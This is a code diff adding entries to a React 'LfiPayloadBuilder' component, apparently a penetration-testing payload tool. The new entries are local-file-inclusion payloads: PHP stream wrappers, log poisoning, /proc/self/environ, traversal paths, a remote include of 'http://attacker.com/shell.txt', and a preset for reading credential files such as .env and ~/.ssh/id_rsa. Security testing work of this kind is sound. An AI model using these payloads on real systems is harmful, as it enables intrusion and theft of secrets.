@@ -19,6 +19,17 @@ export function LfiPayloadBuilder() {
     { label: 'PHP Filter (Read)', code: 'php://filter/read=convert.base64-encode/resource=/etc/passwd' },
     { label: 'PHP Expect', code: 'expect://id' },
     { label: 'PHP Data', code: 'data://text/plain;base64,SGVsbG8gd29ybGQ=' },
+    { label: 'PHP Input (POST 바디)', code: 'php://input' },
+    { label: 'PHAR Archive', code: 'phar://uploads/archive.phar/file.txt' },
+    { label: 'ZIP Archive', code: 'zip://uploads/archive.zip#file.txt' },
+    { label: 'Iconv Filter Chain (대표 형태)', code: 'php://filter/convert.iconv.UTF-8.UTF-16/resource=TARGET' },
+    { label: 'Apache Access Log Poisoning', code: '/var/log/apache2/access.log (User-Agent에 승인된 진단용 PHP 코드 삽입 후 LFI 확인)' },
+    { label: 'Process Environment', code: '/proc/self/environ' },
+    { label: 'Remote File Include', code: 'http://attacker.com/shell.txt (allow_url_include 활성화 필요)' },
+    { label: '민감 파일 프리셋', code: '/etc/passwd\nwp-config.php\n.env\n~/.ssh/id_rsa\nweb.config\n/proc/self/cmdline' },
+    { label: 'Windows Traversal', code: '..\\..\\..\\..\\windows\\win.ini' },
+    { label: 'Windows Hosts', code: '..\\..\\..\\..\\windows\\system32\\drivers\\etc\\hosts' },
+    { label: 'PHP Filter Chain RCE 참고', code: 'convert.iconv 필터 체인으로 메모리 손상을 유발하는 기법이 알려져 있습니다. 정확한 체인은 재현하지 말고 PHP filter chain generator 같은 자동화 도구를 참고하세요.' },
   ]
 
   return (
